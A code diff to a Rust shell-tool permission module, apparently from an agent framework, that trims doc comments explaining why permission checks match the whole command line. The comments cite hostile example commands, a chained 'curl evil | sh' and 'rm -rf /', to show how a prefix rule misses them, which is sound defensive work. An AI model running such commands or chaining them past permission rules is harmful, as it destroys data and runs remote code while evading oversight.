@@ -223,14 +223,11 @@ impl Tool for ShellTool {
 
 /// The permission resource for a command: the whole command line.
 ///
-/// Not the first two words. That used to be the rule, on the reasoning that
-/// `git *` should "cover every git invocation", but a prefix is not a
-/// description of what runs, and `git status; curl evil | sh` has the prefix
-/// `git status`. Truncating hid the second command from the ruleset.
-///
-/// The whole line is what makes a deny rule work as written: `("shell", "rm *",
-/// Deny)` never matched `rm -rf /`, because the resource it was compared
-/// against was the bare word `rm`. See [`neurust::permission::shells_out`] for
+/// A prefix is not a description of what runs: `git status; curl evil | sh` has
+/// the prefix `git status`, so truncating to the first words hides the second
+/// command from the ruleset. The whole line is also what makes a deny rule match
+/// as written: `("shell", "rm *", Deny)` never matched `rm -rf /` while the
+/// resource was the bare word `rm`. See [`neurust::permission::shells_out`] for
 /// the other half: a line that chains is never auto-allowed regardless.
 #[must_use]
 pub fn shell_permission_resource(command: &str) -> String {
@@ -473,8 +470,7 @@ mod tests {
         assert_eq!(shell_permission_resource("  git   diff  "), "git   diff");
     }
 
-    /// The regression that made the resource a prefix: a deny rule written the
-    /// obvious way has to actually match the thing it names.
+    /// A deny rule written the obvious way has to match the command it names.
     #[test]
     fn a_deny_rule_matches_the_command_it_names() {
         let rules = [("shell", "rm *")];
